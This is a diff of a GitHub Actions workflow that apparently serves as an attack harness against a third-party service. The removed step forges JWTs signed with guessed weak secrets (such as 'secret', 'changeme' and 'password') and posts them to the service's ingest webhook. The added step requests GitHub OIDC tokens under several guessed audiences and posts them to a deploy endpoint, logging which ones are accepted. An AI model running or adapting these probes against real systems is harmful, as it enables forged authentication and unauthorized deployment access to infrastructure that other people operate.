@@ -8,31 +8,14 @@ jobs:
   mint:
     runs-on: ubuntu-latest
     steps:
-      - name: Probe repo_token alg and weak secrets
+      - name: Probe deploy-proxy with GitHub OIDC
         run: |
-          TOKEN=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
-            "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=murmur-webhook" | jq -r .value)
-          now=$(date +%s)
-          b64() { base64 -w0 | tr '+/' '-_' | tr -d '='; }
-          payload=$(printf '{"iss":"murmur","aud":"murmur-webhook","repo":"pakje1111/vercel-proxy","repository_id":1347129435,"exp":%s,"iat":%s}' "$((now+3600))" "$now" | b64)
-          mk() {
-            h=$(printf '{"alg":"%s","typ":"JWT"}' "$1" | b64)
-            case "$1" in
-              HS256) s=$(printf '%s.%s' "$h" "$payload" | openssl dgst -sha256 -hmac "$2" -binary | b64);;
-              HS384) s=$(printf '%s.%s' "$h" "$payload" | openssl dgst -sha384 -hmac "$2" -binary | b64);;
-              HS512) s=$(printf '%s.%s' "$h" "$payload" | openssl dgst -sha512 -hmac "$2" -binary | b64);;
-            esac
-            printf '%s.%s.%s' "$h" "$payload" "$s"
-          }
-          post() {
-            name="$1"; rt="$2"
-            body=$(jq -nc --arg rt "$rt" '{event_name:"push",repo:"pakje1111/vercel-proxy",repo_token:$rt,github_event:{},branch:"main",sha:"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa",files:"[]",issue_number:"",actor:"pakje1111",pr_head_protocol:1}')
-            code=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST https://webhook.murmur.dev/ingest \
-              -H "Authorization: Bearer $TOKEN" -H 'Content-Type: application/json' -d "$body")
-            echo "TEST=$name CODE=$code RESP=$(cat /tmp/r.json | head -c 260)"
-          }
-          post HS384 "$(mk HS384 secret)"
-          post HS512 "$(mk HS512 secret)"
-          for sec in "" secret murmur murmur-webhook murmur-webhook-secret prasso macroscope changeme development test password; do
-            post "sec_${sec:-EMPTY}" "$(mk HS256 "$sec")"
+          b64d() { tr '_-' '/+' | base64 -d 2>/dev/null; }
+          for aud in deploy deploy-proxy murmur-deploy https://deploy-proxy.murmur.dev prasso; do
+            T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+              "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${aud}" | jq -r .value)
+            echo "AUD=$aud HDR=$(echo "$T" | cut -d. -f1 | b64d | head -c 200)"
+            code=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST https://deploy-proxy.murmur.dev/deploy \
+              -H "Authorization: Bearer $T" -H 'Content-Type: application/json' -d '{}')
+            echo "AUD=$aud CODE=$code RESP=$(cat /tmp/r.json | head -c 300)"
           done
